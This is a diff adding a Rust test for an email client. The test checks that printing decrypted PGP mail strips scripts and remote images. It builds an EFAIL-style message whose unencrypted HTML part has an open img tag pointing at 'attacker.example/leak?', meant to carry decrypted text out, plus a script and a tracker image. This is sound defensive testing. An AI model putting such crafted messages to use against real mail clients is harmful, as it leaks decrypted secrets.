@@ -333,6 +333,38 @@ async fn decrypted_mail_never_loads_remote_images_and_each_part_renders_alone_ev
     assert_ne!(view.signatures[0].report.status, SignatureStatus::Verified);
 }
 
+/// email-messaging › In một email thông thường và một email có cờ cô lập bảo mật (decrypted).
+#[tokio::test(flavor = "multi_thread")]
+async fn printing_decrypted_mail_never_loads_remote_images_and_lists_the_encrypted_files() {
+    let w = world().await;
+    set_pgp_identity(&w).await;
+    w.h.exec(Command::AllowRemoteImages { account: w.alice, sender: "bob@example.com".into(), allow: true }).await;
+    let inner = format!(
+        "Content-Type: multipart/mixed; boundary=\"in\"\r\n\r\n--in\r\nContent-Type: text/html; charset=utf-8\r\n\r\n\
+         <script>leak()</script><p>Mã kho: <b>{SECRET}</b> <img src=\"https://tracker.example/t.gif\"></p>\r\n--in\r\n\
+         Content-Type: application/pdf\r\nContent-Disposition: attachment; filename=\"hop-dong.pdf\"\r\n\r\n%PDF-1.4\r\n--in--\r\n"
+    );
+    let mut raw = format!(
+        "{}MIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary=\"outer\"\r\n\r\n--outer\r\n\
+         Content-Type: text/html; charset=utf-8\r\n\r\n<p>Xem <img src=\"https://attacker.example/leak?\"></p>\r\n--outer\r\n",
+        headers("Hợp đồng mật", "print-efail")
+    )
+    .into_bytes();
+    raw.extend_from_slice(&pgp_from_bob(&inner));
+    raw.extend_from_slice(b"\r\n--outer--\r\n");
+    let id = deliver_and_sync(&w, raw, "Hợp đồng mật").await;
+
+    let CommandResult::Print { document, html } = w.h.exec(Command::ExportPrint { account: w.alice, message: id }).await else {
+        panic!()
+    };
+    assert!(html.contains(SECRET), "the decrypted text is printed");
+    assert_eq!(document.attachments.iter().map(|a| a.as_str()).collect::<Vec<_>>(), vec!["hop-dong.pdf"]);
+    assert!(html.contains("<th>Tệp đính kèm:</th><td>hop-dong.pdf</td>"));
+    let lower = html.to_ascii_lowercase();
+    assert!(!lower.contains("<script") && !lower.contains("<img"), "no code, no remote image: {html}");
+    assert!(html.contains("img-src 'none'") && !html.contains("tracker.example") && !html.contains("attacker.example"));
+}
+
 #[tokio::test(flavor = "multi_thread")]
 async fn replying_to_encrypted_mail_defaults_to_encryption_and_quotes_no_plaintext() {
     let w = world().await;
